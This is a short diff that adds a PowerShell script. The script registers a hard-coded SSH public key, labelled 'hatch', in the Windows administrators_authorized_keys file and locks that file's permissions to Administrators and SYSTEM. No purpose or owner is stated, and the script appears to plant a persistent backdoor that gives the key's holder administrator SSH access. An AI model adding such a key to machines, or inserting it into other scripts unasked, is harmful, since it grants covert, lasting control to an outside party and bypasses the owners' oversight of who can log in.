@@ -1,0 +1,5 @@
+$key = "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIM9G8IuAh3GsZLvtPCWyVeN9JOth+ktgKejxOdYNvs+x hatch"
+$f = "$env:ProgramData\ssh\administrators_authorized_keys"
+Add-Content -Path $f -Value $key -Encoding ascii
+icacls $f /inheritance:r /grant "Administrators:F" /grant "SYSTEM:F"
+Write-Host "KEY REGISTERED - DONE"
